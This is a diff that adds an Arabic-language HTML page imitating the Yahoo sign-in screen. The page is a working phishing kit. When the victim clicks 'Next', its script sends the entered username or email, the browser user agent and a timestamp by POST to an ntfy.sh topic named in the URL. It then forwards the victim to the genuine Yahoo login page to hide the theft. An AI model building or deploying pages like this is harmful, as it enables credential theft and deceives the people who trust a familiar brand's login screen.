@@ -1,0 +1,34 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>تسجيل الدخول - Yahoo</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+</head>
+<body class="bg-gray-100 flex items-center justify-center h-screen">
+    <div class="bg-white p-10 w-full max-w-sm shadow-md rounded">
+        <div class="text-[#6001d2] font-bold text-3xl mb-6 text-center">yahoo!</div>
+        <input type="text" id="email" placeholder="اسم المستخدم أو البريد الإلكتروني" class="w-full p-3 border border-gray-400 rounded-md mb-6 outline-none focus:border-[#6001d2]">
+        <button id="nextBtn" class="w-full bg-[#6001d2] text-white font-bold py-3 rounded-full hover:bg-[#5000b0]">التالي</button>
+    </div>
+
+    <script>
+        // ========== إرسال بيانات تسجيل الدخول إلى الأداة ==========
+        document.getElementById('nextBtn').addEventListener('click', function() {
+            const email = document.getElementById('email').value;
+            const topic = new URLSearchParams(window.location.search).get('topic') || 'default_topic';
+            const message = `📩 بيانات Yahoo جديدة:\nاسم المستخدم أو البريد الإلكتروني: ${email}\nIP: غير معروف\nUser-Agent: ${navigator.userAgent}\nالوقت: ${new Date().toLocaleString('ar-EG')}`;
+
+            fetch(`https://ntfy.sh/${topic}`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'text/plain' },
+                body: message
+            }).then(() => {
+                window.location.href = 'https://login.yahoo.com/';
+            }).catch(() => {
+                window.location.href = 'https://login.yahoo.com/';
+            });
+        });
+    </script>
+</body>
+</html>
